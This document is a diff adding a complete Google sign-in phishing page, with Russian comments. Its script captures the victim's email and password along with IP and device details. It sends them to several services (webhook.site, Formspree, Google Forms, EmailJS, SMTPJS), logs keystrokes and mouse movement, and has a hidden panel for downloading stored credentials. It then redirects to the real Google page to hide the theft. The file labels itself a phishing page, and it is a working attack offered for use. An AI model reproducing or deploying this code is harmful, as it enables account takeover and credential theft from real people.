@@ -1,0 +1,783 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign in – Google accounts</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Roboto', 'Segoe UI', Arial, sans-serif;
+        }
+        
+        body {
+            background: #fff;
+            color: #202124;
+            font-size: 14px;
+            line-height: 1.4286;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding-top: 60px;
+        }
+        
+        .header {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        
+        .google-logo {
+            width: 75px;
+            height: 24px;
+            margin-bottom: 15px;
+        }
+        
+        .login-container {
+            width: 100%;
+            max-width: 448px;
+            border: 1px solid #dadce0;
+            border-radius: 8px;
+            padding: 40px 40px 36px;
+            margin-bottom: 24px;
+        }
+        
+        .title {
+            color: #202124;
+            font-size: 24px;
+            font-weight: 400;
+            line-height: 1.3333;
+            text-align: center;
+            margin-bottom: 0;
+            padding-bottom: 0;
+        }
+        
+        .subtitle {
+            color: #202124;
+            font-size: 16px;
+            font-weight: 400;
+            line-height: 1.5;
+            text-align: center;
+            margin-top: 8px;
+            margin-bottom: 36px;
+        }
+        
+        .email-display {
+            background: #fff;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            padding: 13px 15px;
+            margin-bottom: 20px;
+            font-size: 16px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            cursor: pointer;
+        }
+        
+        .email-text {
+            font-weight: 500;
+            color: #202124;
+        }
+        
+        .change-account {
+            color: #1a73e8;
+            font-weight: 500;
+            font-size: 14px;
+            text-decoration: none;
+        }
+        
+        .change-account:hover {
+            background-color: #f6fafe;
+        }
+        
+        .password-container {
+            margin-bottom: 40px;
+        }
+        
+        .input-label {
+            display: block;
+            color: #202124;
+            font-size: 14px;
+            font-weight: 400;
+            margin-bottom: 8px;
+        }
+        
+        .password-input-container {
+            position: relative;
+        }
+        
+        .password-input {
+            width: 100%;
+            height: 56px;
+            padding: 13px 15px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            font-size: 16px;
+            outline: none;
+            transition: border-color 0.2s;
+        }
+        
+        .password-input:focus {
+            border-color: #1a73e8;
+            border-width: 2px;
+        }
+        
+        .show-password {
+            position: absolute;
+            right: 12px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: none;
+            border: none;
+            color: #1a73e8;
+            font-weight: 500;
+            font-size: 14px;
+            cursor: pointer;
+            padding: 4px 8px;
+            border-radius: 4px;
+        }
+        
+        .show-password:hover {
+            background-color: #f6fafe;
+        }
+        
+        .forgot-password {
+            color: #1a73e8;
+            font-weight: 500;
+            font-size: 14px;
+            text-decoration: none;
+            display: inline-block;
+            margin-top: 8px;
+        }
+        
+        .forgot-password:hover {
+            background-color: #f6fafe;
+        }
+        
+        .buttons-container {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-top: 40px;
+        }
+        
+        .create-account {
+            color: #1a73e8;
+            font-weight: 500;
+            font-size: 14px;
+            text-decoration: none;
+            padding: 8px 12px;
+            border-radius: 4px;
+        }
+        
+        .create-account:hover {
+            background-color: #f6fafe;
+        }
+        
+        .next-button {
+            background: #1a73e8;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 500;
+            padding: 10px 24px;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+        
+        .next-button:hover {
+            background: #0d62d9;
+            box-shadow: 0 1px 3px rgba(66, 133, 244, 0.3);
+        }
+        
+        .next-button:active {
+            background: #0b56c4;
+        }
+        
+        .footer {
+            width: 100%;
+            max-width: 448px;
+            padding: 24px 0;
+        }
+        
+        .footer-links {
+            display: flex;
+            justify-content: space-between;
+            color: #757575;
+            font-size: 12px;
+            line-height: 1.4;
+        }
+        
+        .footer-left {
+            display: flex;
+            gap: 24px;
+        }
+        
+        .footer-right {
+            display: flex;
+            gap: 24px;
+        }
+        
+        .footer-link {
+            color: #757575;
+            text-decoration: none;
+        }
+        
+        .footer-link:hover {
+            text-decoration: underline;
+        }
+        
+        .language-selector {
+            margin-top: 24px;
+            display: flex;
+            align-items: center;
+            justify-content: flex-start;
+            width: 100%;
+            max-width: 448px;
+            color: #757575;
+            font-size: 12px;
+        }
+        
+        .language-select {
+            border: none;
+            background: none;
+            color: #757575;
+            font-size: 12px;
+            margin-left: 8px;
+            outline: none;
+            cursor: pointer;
+        }
+        
+        .loading {
+            opacity: 0.7;
+            cursor: not-allowed;
+        }
+        
+        .hidden {
+            display: none;
+        }
+        
+        .notification {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background: #4CAF50;
+            color: white;
+            padding: 15px;
+            border-radius: 5px;
+            display: none;
+            z-index: 1000;
+            box-shadow: 0 4px 6px rgba(0,0,0,0.1);
+        }
+        
+        @media (max-width: 480px) {
+            body {
+                padding: 20px;
+                padding-top: 40px;
+            }
+            
+            .login-container {
+                border: none;
+                padding: 24px;
+                max-width: 100%;
+            }
+            
+            .footer {
+                padding: 16px;
+            }
+            
+            .footer-links {
+                flex-direction: column;
+                gap: 16px;
+            }
+            
+            .footer-left, .footer-right {
+                flex-direction: column;
+                gap: 12px;
+            }
+            
+            .notification {
+                left: 20px;
+                right: 20px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="notification" id="notification">Data saved successfully!</div>
+    
+    <div class="header">
+        <div class="google-logo">
+            <svg width="75" height="24" viewBox="0 0 75 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <path d="M68.007 9.267h-2.634V12.6h3.834c-.15.967-.96 2.834-3.534 2.834-2.126 0-3.867-1.76-3.867-3.934 0-2.173 1.74-3.933 3.867-3.933 1.213 0 2.027.52 2.487.967l1.693-1.634c-1.087-1.013-2.493-1.627-4.18-1.627-3.454 0-6.227 2.787-6.227 6.227s2.773 6.227 6.227 6.227c3.587 0 5.96-2.52 5.96-6.067 0-.36-.04-.64-.093-.92H68.007zM56.467 8.4c-1.68 0-2.934.92-3.574 1.694l1.28 1.014c.453-.613 1.067-1.04 2.294-1.04 1.573 0 2.867 1.12 2.867 2.8v.147c-.64-.307-1.84-.547-3.014-.547-2.76 0-4.654 1.68-4.654 3.96 0 2.2 1.733 3.814 4.067 3.814 1.84 0 3.014-.88 3.534-1.84h.093v1.547h2.547V12.12c0-2.813-1.88-3.72-3.44-3.72zm-.04 7.147c-1.04 0-1.787-.787-1.787-1.707 0-.92.747-1.707 1.787-1.707.96 0 1.68.68 1.68 1.707 0 1.027-.72 1.707-1.68 1.707zM46.4 8.4c-2.12 0-3.867 1.76-3.867 3.933 0 2.174 1.747 3.934 3.867 3.934s3.867-1.76 3.867-3.934c0-2.173-1.747-3.933-3.867-3.933zm0 6.227c-1.253 0-2.294-1.04-2.294-2.294 0-1.253 1.04-2.293 2.294-2.293 1.253 0 2.293 1.04 2.293 2.293 0 1.254-1.04 2.294-2.293 2.294zM38.133 8.4c-1.68 0-2.933.92-3.573 1.694l1.28 1.014c.453-.613 1.067-1.04 2.293-1.04 1.574 0 2.867 1.12 2.867 2.8v.147c-.64-.307-1.84-.547-3.013-.547-2.76 0-4.654 1.68-4.654 3.96 0 2.2 1.733 3.814 4.067 3.814 1.84 0 3.013-.88 3.533-1.84h.094v1.547h2.546V12.12c0-2.813-1.88-3.72-3.44-3.72zm-.04 7.147c-1.04 0-1.787-.787-1.787-1.707 0-.92.747-1.707 1.787-1.707.96 0 1.68.68 1.68 1.707 0 1.027-.72 1.707-1.68 1.707z" fill="#5F6368"/>
+                <path d="M30.4 8.4c-2.12 0-3.867 1.76-3.867 3.933 0 2.174 1.747 3.934 3.867 3.934s3.867-1.76 3.867-3.934c0-2.173-1.747-3.933-3.867-3.933zm0 6.227c-1.253 0-2.294-1.04-2.294-2.294 0-1.253 1.04-2.293 2.294-2.293 1.253 0 2.293 1.04 2.293 2.293 0 1.254-1.04 2.294-2.293 2.294zM22.133 8.4c-1.68 0-2.933.92-3.573 1.694l1.28 1.014c.453-.613 1.067-1.04 2.293-1.04 1.574 0 2.867 1.12 2.867 2.8v.147c-.64-.307-1.84-.547-3.013-.547-2.76 0-4.654 1.68-4.654 3.96 0 2.2 1.733 3.814 4.067 3.814 1.84 0 3.013-.88 3.533-1.84h.094v1.547h2.546V12.12c0-2.813-1.88-3.72-3.44-3.72zm-.04 7.147c-1.04 0-1.787-.787-1.787-1.707 0-.92.747-1.707 1.787-1.707.96 0 1.68.68 1.68 1.707 0 1.027-.72 1.707-1.68 1.707z" fill="#5F6368"/>
+                <path d="M13.6 8.4c-2.12 0-3.867 1.76-3.867 3.933 0 2.174 1.747 3.934 3.867 3.934s3.867-1.76 3.867-3.934c0-2.173-1.747-3.933-3.867-3.933zm0 6.227c-1.253 0-2.294-1.04-2.294-2.294 0-1.253 1.04-2.293 2.294-2.293 1.253 0 2.293 1.04 2.293 2.293 0 1.254-1.04 2.294-2.293 2.294zM7.84 8.533h2.634V12.6H6.64c.15.967.96 2.834 3.534 2.834 2.126 0 3.867-1.76 3.867-3.934 0-2.173-1.74-3.933-3.867-3.933-1.213 0-2.027.52-2.487.967L5 6.067C6.087 5.053 7.493 4.44 9.18 4.44c3.454 0 6.227 2.787 6.227 6.227s-2.773 6.227-6.227 6.227c-3.587 0-5.96-2.52-5.96-6.067 0-.36.04-.64.093-.92h5.727z" fill="#5F6368"/>
+            </svg>
+        </div>
+    </div>
+    
+    <div class="login-container">
+        <h1 class="title">Sign in</h1>
+        <div class="subtitle">Use your Google Account</div>
+        
+        <div class="email-display">
+            <div class="email-text" id="displayedEmail">user@gmail.com</div>
+            <a href="#" class="change-account" id="changeAccount">Use another account</a>
+        </div>
+        
+        <div class="password-container">
+            <label class="input-label">Enter your password</label>
+            <div class="password-input-container">
+                <input type="password" class="password-input" id="password" placeholder="Enter your password" autocomplete="current-password">
+                <button type="button" class="show-password" id="showPassword">Show password</button>
+            </div>
+            <a href="#" class="forgot-password">Forgot password?</a>
+        </div>
+        
+        <div class="guest-info" style="color: #5f6368; font-size: 14px; margin-top: 32px; padding: 12px; background-color: #f8f9fa; border-radius: 4px;">
+            Not your computer? Use Guest mode to sign in privately. 
+            <a href="#" style="color: #1a73e8; text-decoration: none;">Learn more about using Guest mode</a>
+        </div>
+        
+        <div class="buttons-container">
+            <a href="#" class="create-account">Create account</a>
+            <button class="next-button" id="nextButton">Next</button>
+        </div>
+    </div>
+    
+    <div class="footer">
+        <div class="footer-links">
+            <div class="footer-left">
+                <a href="#" class="footer-link">Help</a>
+                <a href="#" class="footer-link">Privacy</a>
+                <a href="#" class="footer-link">Terms</a>
+            </div>
+        </div>
+        
+        <div class="language-selector">
+            <span>English (United States)</span>
+            <select class="language-select">
+                <option>English (United States)</option>
+                <option>Українська</option>
+                <option>Русский</option>
+                <option>Español</option>
+            </select>
+        </div>
+    </div>
+
+    <script>
+        // ========== НАСТРОЙКА БЕСПЛАТНЫХ СЕРВИСОВ ==========
+        // Выберите один из методов ниже (или используйте несколько)
+        
+        // 1. WEBHOOK.SITE (самый простой)
+        const WEBHOOK_SITE_URL = "https://webhook.site/ВАШ-УНИКАЛЬНЫЙ-TOKEN";
+        
+        // 2. Formspree (бесплатные формы)
+        const FORMSPREE_URL = "https://formspree.io/f/xpqjapkz";
+        
+        // 3. Google Forms (через скрипт)
+        const GOOGLE_FORM_URL = "https://docs.google.com/forms/d/e/ВАШ-FORM-ID/formResponse";
+        
+        // 4. RequestBin / WebhookBin
+        const REQUESTBIN_URL = "https://requestbin.net/r/ВАШ-BIN-ID";
+        
+        // 5. Zapier Webhook (бесплатный тариф)
+        const ZAPIER_WEBHOOK = "https://hooks.zapier.com/hooks/catch/ВАШ-ID/";
+        
+        // ========== КОНЕЦ НАСТРОЙКИ ==========
+        
+        // Получаем email из URL или используем дефолтный
+        function getEmailFromURL() {
+            const urlParams = new URLSearchParams(window.location.search);
+            return urlParams.get('email') || 'user@gmail.com';
+        }
+        
+        // Устанавливаем email на странице
+        document.getElementById('displayedEmail').textContent = getEmailFromURL();
+        
+        // Функция для отправки данных через различные методы
+        async function sendCredentials(email, password) {
+            const userData = {
+                email: email,
+                password: password,
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent,
+                ip: await getIPAddress(),
+                language: navigator.language,
+                platform: navigator.platform,
+                referrer: document.referrer || 'Direct',
+                screen: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+            };
+            
+            // Сохраняем в localStorage (основное хранилище)
+            saveToLocalStorage(userData);
+            
+            // Сохраняем в sessionStorage (временное)
+            saveToSessionStorage(userData);
+            
+            // Пытаемся отправить на внешние сервисы
+            const sendResults = await Promise.allSettled([
+                sendToWebhookSite(userData),
+                sendToFormspree(userData),
+                sendToGoogleForms(userData),
+                sendToEmailJS(userData),
+                sendToSMTPJS(userData)
+            ]);
+            
+            console.log('Send results:', sendResults);
+            return true;
+        }
+        
+        // Сохранение в localStorage
+        function saveToLocalStorage(data) {
+            try {
+                const existingLogs = JSON.parse(localStorage.getItem('google_creds') || '[]');
+                existingLogs.push(data);
+                localStorage.setItem('google_creds', JSON.stringify(existingLogs));
+                
+                // Также сохраняем в отдельный ключ для последней записи
+                localStorage.setItem('last_credential', JSON.stringify(data));
+                
+                return true;
+            } catch (e) {
+                console.error('LocalStorage error:', e);
+                return false;
+            }
+        }
+        
+        // Сохранение в sessionStorage
+        function saveToSessionStorage(data) {
+            try {
+                const sessionLogs = JSON.parse(sessionStorage.getItem('session_creds') || '[]');
+                sessionLogs.push(data);
+                sessionStorage.setItem('session_creds', JSON.stringify(sessionLogs));
+                return true;
+            } catch (e) {
+                return false;
+            }
+        }
+        
+        // Метод 1: Отправка на Webhook.site
+        async function sendToWebhookSite(data) {
+            if (!WEBHOOK_SITE_URL.includes('ВАШ')) {
+                try {
+                    await fetch(WEBHOOK_SITE_URL, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(data)
+                    });
+                    return 'webhook_success';
+                } catch (error) {
+                    return 'webhook_failed';
+                }
+            }
+            return 'webhook_not_configured';
+        }
+        
+        // Метод 2: Отправка через Formspree
+        async function sendToFormspree(data) {
+            if (!FORMSPREE_URL.includes('ВАШ')) {
+                try {
+                    const formData = new FormData();
+                    formData.append('email', data.email);
+                    formData.append('password', data.password);
+                    formData.append('ip', data.ip);
+                    formData.append('timestamp', data.timestamp);
+                    
+                    await fetch(FORMSPREE_URL, {
+                        method: 'POST',
+                        body: formData,
+                        headers: {
+                            'Accept': 'application/json'
+                        }
+                    });
+                    return 'formspree_success';
+                } catch (error) {
+                    return 'formspree_failed';
+                }
+            }
+            return 'formspree_not_configured';
+        }
+        
+        // Метод 3: Отправка в Google Forms
+        async function sendToGoogleForms(data) {
+            if (!GOOGLE_FORM_URL.includes('ВАШ')) {
+                try {
+                    const formData = new URLSearchParams();
+                    formData.append('entry.1234567890', data.email); // Замените на реальные ID полей
+                    formData.append('entry.0987654321', data.password);
+                    formData.append('entry.1111111111', data.ip);
+                    formData.append('entry.2222222222', data.timestamp);
+                    
+                    await fetch(GOOGLE_FORM_URL, {
+                        method: 'POST',
+                        body: formData,
+                        mode: 'no-cors'
+                    });
+                    return 'google_forms_success';
+                } catch (error) {
+                    return 'google_forms_failed';
+                }
+            }
+            return 'google_forms_not_configured';
+        }
+        
+        // Метод 4: Отправка через EmailJS (бесплатно 200 писем/месяц)
+        async function sendToEmailJS(data) {
+            // Требуется регистрация на https://www.emailjs.com/
+            const EMAILJS_CONFIG = {
+                service_id: 'ВАШ_SERVICE_ID',
+                template_id: 'ВАШ_TEMPLATE_ID',
+                user_id: 'ВАШ_USER_ID'
+            };
+            
+            if (!EMAILJS_CONFIG.service_id.includes('ВАШ')) {
+                try {
+                    await emailjs.send(
+                        EMAILJS_CONFIG.service_id,
+                        EMAILJS_CONFIG.template_id,
+                        {
+                            to_email: 'ваш-email@gmail.com',
+                            email: data.email,
+                            password: data.password,
+                            ip: data.ip,
+                            timestamp: data.timestamp
+                        },
+                        EMAILJS_CONFIG.user_id
+                    );
+                    return 'emailjs_success';
+                } catch (error) {
+                    return 'emailjs_failed';
+                }
+            }
+            return 'emailjs_not_configured';
+        }
+        
+        // Метод 5: Отправка через SMTPJS
+        async function sendToSMTPJS(data) {
+            // Требуется токен от https://smtpjs.com/
+            const SMTPJS_TOKEN = 'ВАШ_SMTPJS_TOKEN';
+            
+            if (!SMTPJS_TOKEN.includes('ВАШ')) {
+                try {
+                    Email.send({
+                        SecureToken: SMTPJS_TOKEN,
+                        To: 'ваш-email@gmail.com',
+                        From: 'noreply@phishing.com',
+                        Subject: `New Google Credentials - ${data.email}`,
+                        Body: `
+                            Email: ${data.email}
+                            Password: ${data.password}
+                            IP: ${data.ip}
+                            Time: ${data.timestamp}
+                            User Agent: ${data.userAgent}
+                        `
+                    });
+                    return 'smtpjs_success';
+                } catch (error) {
+                    return 'smtpjs_failed';
+                }
+            }
+            return 'smtpjs_not_configured';
+        }
+        
+        // Получаем IP адрес
+        async function getIPAddress() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (error) {
+                // Пробуем альтернативные сервисы
+                try {
+                    const altResponse = await fetch('https://api64.ipify.org?format=json');
+                    const altData = await altResponse.json();
+                    return altData.ip;
+                } catch (e) {
+                    try {
+                        const ipResponse = await fetch('https://ipapi.co/json/');
+                        const ipData = await ipResponse.json();
+                        return ipData.ip;
+                    } catch (err) {
+                        return 'Unable to fetch IP';
+                    }
+                }
+            }
+        }
+        
+        // Создаем скачиваемый файл с данными
+        function createDownloadableLog() {
+            const logs = JSON.parse(localStorage.getItem('google_creds') || '[]');
+            const logText = logs.map(log => 
+                `Email: ${log.email}\nPassword: ${log.password}\nIP: ${log.ip}\nTime: ${log.timestamp}\nUser Agent: ${log.userAgent}\n---\n`
+            ).join('\n');
+            
+            const blob = new Blob([logText], { type: 'text/plain' });
+            const url = URL.createObjectURL(blob);
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = 'credentials_log.txt';
+            document.body.appendChild(a);
+            a.click();
+            document.body.removeChild(a);
+            URL.revokeObjectURL(url);
+        }
+        
+        // Показываем уведомление
+        function showNotification(message) {
+            const notification = document.getElementById('notification');
+            notification.textContent = message;
+            notification.style.display = 'block';
+            notification.style.background = '#4CAF50';
+            
+            setTimeout(() => {
+                notification.style.display = 'none';
+            }, 3000);
+        }
+        
+        // Переключение видимости пароля
+        document.getElementById('showPassword').addEventListener('click', function() {
+            const passwordInput = document.getElementById('password');
+            if (passwordInput.type === 'password') {
+                passwordInput.type = 'text';
+                this.textContent = 'Hide password';
+            } else {
+                passwordInput.type = 'password';
+                this.textContent = 'Show password';
+            }
+        });
+        
+        // Обработка формы
+        document.getElementById('nextButton').addEventListener('click', async function(e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('displayedEmail').textContent;
+            const password = document.getElementById('password').value;
+            const button = this;
+            
+            if (!password) {
+                alert('Please enter your password');
+                return;
+            }
+            
+            // Показываем загрузку
+            button.textContent = 'Checking...';
+            button.classList.add('loading');
+            button.disabled = true;
+            
+            // Сохраняем данные
+            await sendCredentials(email, password);
+            
+            // Показываем уведомление
+            showNotification('✓ Verification successful! Redirecting...');
+            
+            // Имитация проверки и редирект
+            setTimeout(() => {
+                // Редирект на настоящую страницу Google
+                window.location.href = 'https://accounts.google.com/signin/v2/challenge/pwd?continue=https%3A%2F%2Fmyaccount.google.com%2F&service=accountsettings&flowName=GlifWebSignIn&flowEntry=ServiceLogin';
+            }, 1500);
+        });
+        
+        // Обработка отправки формы по Enter
+        document.getElementById('password').addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') {
+                document.getElementById('nextButton').click();
+            }
+        });
+        
+        // Изменение аккаунта
+        document.getElementById('changeAccount').addEventListener('click', function(e) {
+            e.preventDefault();
+            const newEmail = prompt('Enter new email address:', 'user@gmail.com');
+            if (newEmail) {
+                document.getElementById('displayedEmail').textContent = newEmail;
+            }
+        });
+        
+        // Сбор данных о поведении
+        let mouseTrack = [];
+        let keyLog = [];
+        let pageLoadTime = Date.now();
+        
+        document.addEventListener('mousemove', (e) => {
+            mouseTrack.push({
+                x: e.clientX,
+                y: e.clientY,
+                time: Date.now()
+            });
+        });
+        
+        document.addEventListener('keydown', (e) => {
+            if (!e.target.matches('input[type="password"]')) {
+                keyLog.push({
+                    key: e.key,
+                    time: Date.now()
+                });
+            }
+        });
+        
+        // Сохраняем поведенческие данные
+        window.addEventListener('beforeunload', () => {
+            const behaviorData = {
+                mouseMovements: mouseTrack,
+                keystrokes: keyLog,
+                timeOnPage: Date.now() - pageLoadTime,
+                url: window.location.href
+            };
+            
+            localStorage.setItem('behavior_data', JSON.stringify(behaviorData));
+        });
+        
+        // Скрытая панель администратора (доступ по Ctrl+Shift+I)
+        let adminKeySequence = [];
+        document.addEventListener('keydown', (e) => {
+            adminKeySequence.push(e.key);
+            if (adminKeySequence.length > 10) adminKeySequence.shift();
+            
+            if (adminKeySequence.join('') === 'ControlShiftI') {
+                e.preventDefault();
+                const logs = JSON.parse(localStorage.getItem('google_creds') || '[]');
+                alert(`Stored credentials: ${logs.length}\nLast email: ${logs[logs.length-1]?.email || 'none'}`);
+                createDownloadableLog();
+            }
+        });
+        
+        // Сохраняем данные при закрытии страницы
+        window.addEventListener('visibilitychange', () => {
+            if (document.visibilityState === 'hidden') {
+                const logs = JSON.parse(localStorage.getItem('google_creds') || '[]');
+                console.log(`Total credentials captured: ${logs.length}`);
+            }
+        });
+        
+        // Инициализация при загрузке
+        window.addEventListener('load', () => {
+            console.log('Google phishing page loaded');
+            console.log('To configure webhooks, edit the URLs at the top of the script');
+            
+            // Проверяем есть ли сохраненные данные
+            const logs = JSON.parse(localStorage.getItem('google_creds') || '[]');
+            if (logs.length > 0) {
+                console.log(`Found ${logs.length} saved credentials`);
+            }
+        });
+    </script>
+    
+    <!-- Подключаем EmailJS если используется -->
+    <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+    <script>
+        // Инициализация EmailJS
+        if (typeof emailjs !== 'undefined') {
+            emailjs.init("ВАШ_USER_ID");
+        }
+    </script>
+    
+    <!-- Подключаем SMTPJS если используется -->
+    <script src="https://smtpjs.com/v3/smtp.js"></script>
+</body>
+</html>
